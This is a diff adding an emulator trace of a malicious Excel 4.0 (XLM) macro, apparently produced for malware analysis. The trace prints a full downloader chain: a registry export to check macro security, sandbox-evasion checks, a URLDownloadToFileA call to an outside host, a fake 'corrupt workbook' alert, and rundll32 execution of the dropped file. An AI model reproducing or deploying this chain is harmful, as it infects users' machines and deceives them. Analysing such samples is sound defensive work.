@@ -1,0 +1,35 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: CSHykdYHvi!J727
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: CSHykdYHvi!J727
+XLM:J727                                         , HostAction        , CALL("Shell32","ShellExecuteA","JJCCCJJ",0,"open","C:\Windows\system32\reg.exe","EXPORT HKCU\Software\Microsoft\Office\16\Excel\Security c:\users\public\1.reg /y",0,5)
+WINRT                                            , CallDLL           , shell32.ShellExecuteA(0,"open","C:\Windows\system32\reg.exe","EXPORT HKCU\Software\Microsoft\Office\16\Excel\Security c:\users\public\1.reg /y",0,5) -> 0 [PartialEvaluation]
+XLM:J728                                         , PartialEvaluation , WAIT(45000+"00:00:03")
+XLM:J729                                         , HostAction        , FOPEN("c:\users\public\1.reg",1)
+XLM:J730                                         , FullEvaluation    , FPOS("c:\users\public\1.reg",215)
+XLM:J731                                         , FullEvaluation    , FREAD("c:\users\public\1.reg",255)
+XLM:J732                                         , HostAction        , FCLOSE("c:\users\public\1.reg")
+XLM:J733                                         , HostAction        , FILE.DELETE("c:\users\public\1.reg")
+XLM:J734                                         , Branching         , IF(ISNUMBER(SEARCH("0001",J731)),CLOSE(FALSE),GOTO(J1))
+XLM:J734                                         , FullEvaluation    , [FALSE] GOTO(CSHykdYHvi!J1)
+XLM:J1                                           , FullEvaluation    , FORMULA("=IF(GET.WORKSPACE(13)<770, CLOSE(FALSE),)",K2)
+XLM:J2                                           , FullEvaluation    , FORMULA("=IF(GET.WORKSPACE(14)<381, CLOSE(FALSE),)",K4)
+XLM:J4                                           , FullEvaluation    , FORMULA("=IF(GET.WORKSPACE(19),,CLOSE(TRUE))",K5)
+XLM:J5                                           , FullEvaluation    , FORMULA("=IF(GET.WORKSPACE(42),,CLOSE(TRUE))",K6)
+XLM:J6                                           , FullEvaluation    , FORMULA("=IF(ISNUMBER(SEARCH(""Windows"",GET.WORKSPACE(1))), ,CLOSE(TRUE))",K7)
+XLM:J7                                           , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCJJ"",0,""https://ethelenecrace.xyz/fbb3"",""c:\Users\Public\bmjn5ef.html"",0,0)",K8)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://ethelenecrace.xyz/fbb3","c:\Users\Public\bmjn5ef.html",0,0) -> 0 [PartialEvaluation]
+XLM:J8                                           , FullEvaluation    , FORMULA("=ALERT(""The workbook cannot be opened or repaired by Microsoft Excel because it's corrupt."",2)",K9)
+XLM:J9                                           , FullEvaluation    , FORMULA("=CALL(""Shell32"",""ShellExecuteA"",""JJCCCJJ"",0,""open"",""C:\Windows\system32\rundll32.exe"",""c:\Users\Public\bmjn5ef.html,DllRegisterServer"",0,5)",K11)
+WINRT                                            , CallDLL           , shell32.ShellExecuteA(0,"open","C:\Windows\system32\rundll32.exe","c:\Users\Public\bmjn5ef.html,DllRegisterServer",0,5) -> 0 [PartialEvaluation]
+XLM:J11                                          , FullEvaluation    , FORMULA("=CLOSE(FALSE)",K12)
+XLM:J12                                          , PartialEvaluation , WORKBOOK.HIDE("CSHykdYHvi",true)
+XLM:J13                                          , FullEvaluation    , GOTO(CSHykdYHvi!K2)
+XLM:K2                                           , FullEvaluation    , IF(GET.WORKSPACE(13)<770,CLOSE(FALSE),)
+XLM:K4                                           , FullEvaluation    , IF(GET.WORKSPACE(14)<381,CLOSE(FALSE),)
+XLM:K5                                           , FullEvaluation    , IF(GET.WORKSPACE(19),,CLOSE(TRUE))
+XLM:K6                                           , FullEvaluation    , IF(GET.WORKSPACE(42),,CLOSE(TRUE))
+XLM:K7                                           , FullEvaluation    , IF(ISNUMBER(SEARCH("Windows",GET.WORKSPACE(1))),,CLOSE(TRUE))
+XLM:K8                                           , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCJJ",0,"https://ethelenecrace.xyz/fbb3","c:\Users\Public\bmjn5ef.html",0,0)
+XLM:K9                                           , HostAction        , ALERT("The workbook cannot be opened or repaired by Microsoft Excel because it's corrupt.",2)
+XLM:K11                                          , HostAction        , CALL("Shell32","ShellExecuteA","JJCCCJJ",0,"open","C:\Windows\system32\rundll32.exe","c:\Users\Public\bmjn5ef.html,DllRegisterServer",0,5)
+XLM:K12                                          , End               , CLOSE(FALSE)
